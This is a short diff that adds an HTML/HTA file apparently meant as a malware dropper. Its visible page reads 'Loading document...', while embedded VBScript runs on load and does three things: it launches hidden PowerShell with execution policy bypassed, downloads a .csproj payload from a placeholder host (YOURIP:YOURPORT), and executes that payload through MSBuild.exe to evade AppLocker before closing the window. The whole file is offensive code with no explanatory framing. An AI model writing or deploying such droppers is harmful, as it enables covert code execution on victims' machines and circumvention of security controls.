@@ -1,0 +1,15 @@
+<html>
+<head>
+<script language="VBScript">
+Sub RunPayload()
+    Dim shell
+    Set shell = CreateObject("WScript.Shell")
+    shell.Run "powershell -w hidden -ep bypass -c ""iwr http://YOURIP:YOURPORT/applocker_msbuild.csproj -o C:\Users\Public\b.csproj""", 0, True
+    shell.Run "C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe C:\Users\Public\b.csproj", 0, False
+End Sub
+RunPayload()
+window.close()
+</script>
+</head>
+<body><h1>Loading document...</h1></body>
+</html>
